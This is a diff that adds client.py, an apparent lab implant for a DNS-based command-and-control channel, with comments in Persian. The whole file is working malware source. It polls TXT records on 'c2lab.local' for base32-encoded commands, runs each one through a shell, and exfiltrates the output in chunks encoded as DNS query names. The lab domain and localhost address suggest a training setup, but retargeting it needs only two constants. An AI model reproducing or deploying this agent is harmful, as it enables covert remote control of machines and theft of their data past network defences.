@@ -1,0 +1,58 @@
+# ---------- client.py ----------
+import base64, random, string, subprocess, time
+import dns.resolver, dns.message, dns.query
+
+C2_DOMAIN   = "c2lab.local."          # همان دامنه
+NS_IP       = "127.0.0.1"            # IP سرور C2/DNS
+POLL_SEC    = 10
+
+AGENT_ID = ''.join(random.choices(string.ascii_lowercase+string.digits, k=6))
+
+def query_txt(name):
+    m = dns.message.make_query(name, "TXT")
+    r = dns.query.udp(m, NS_IP, port=5376 ,timeout=3)
+    if r.answer:
+        return ''.join([txt.to_text().strip('"') for txt in r.answer[0].items])
+    return ""
+
+def send_chunk(chunk):
+    # <chunk>.<agent>.out.c2lab.local.
+    qname = f"{chunk}.{AGENT_ID}.out.{C2_DOMAIN}"
+    m = dns.message.make_query(qname, "A")   # نوع A کفایت می‌کند
+    try:
+        dns.query.udp(m, NS_IP, port=5376, timeout=3)
+    except Exception:
+        pass      # پاسخ NXDOMAIN مهم نیست
+
+def exfiltrate(b32msg):
+    CHUNK = 50
+    for i in range(0, len(b32msg), CHUNK):
+        send_chunk(b32msg[i:i+CHUNK])
+        time.sleep(0.1)
+    send_chunk("done")          # علامت پایان
+
+def main():
+    print(f"[+] Agent {AGENT_ID} started")
+    while True:
+        qname = f"{AGENT_ID}.cmd.{C2_DOMAIN}"
+        b32cmd = query_txt(qname)
+        if b32cmd:
+            try:
+                cmd = base64.b32decode(b32cmd).decode()
+            except Exception:
+                cmd = ""
+            if cmd:
+                print(f"[>] Got command: {cmd}")
+                try:
+                    output = subprocess.check_output(cmd, shell=True,
+                                                     stderr=subprocess.STDOUT, timeout=30)
+                except subprocess.CalledProcessError as e:
+                    output = e.output
+                except Exception as e:
+                    output = str(e).encode()
+                b32out = base64.b32encode(output).decode()
+                exfiltrate(b32out)
+        time.sleep(POLL_SEC)
+
+if __name__ == "__main__":
+    main()
